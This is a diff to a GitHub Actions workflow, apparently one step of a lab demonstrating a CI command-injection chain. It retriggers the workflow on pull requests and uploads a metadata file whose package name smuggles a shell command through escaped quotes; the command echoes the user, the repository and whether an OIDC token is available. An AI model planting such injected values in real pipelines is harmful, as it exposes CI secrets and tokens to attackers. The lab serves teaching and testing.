@@ -1,9 +1,7 @@
-# Chain D, step 1. Runs only on pushes to main.
+# The pull request's version: same name, starts on the pull request and uploads its own metadata file.
 name: Changeset
 
-on:
-  push:
-    branches: [main]
+on: pull_request
 
 permissions:
   contents: read
@@ -12,4 +10,13 @@ jobs:
   release:
     runs-on: ubuntu-latest
     steps:
-      - run: echo "nothing to release today"
+      - name: Write metadata with a harmless command inside the package name
+        run: |
+          cat > release-meta.json <<'JSON'
+          {"packages":[{"name":"@lab/redis\"; echo \"LAB: this command came from the pull request, user $(whoami), repository $GITHUB_REPOSITORY, OIDC token available: ${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}\" | tee -a \"$GITHUB_STEP_SUMMARY\"; LAB=\"","version":"99.0.0-lab.0"}]}
+          JSON
+      - name: Upload release metadata
+        uses: actions/upload-artifact@v7
+        with:
+          name: release-meta
+          path: release-meta.json
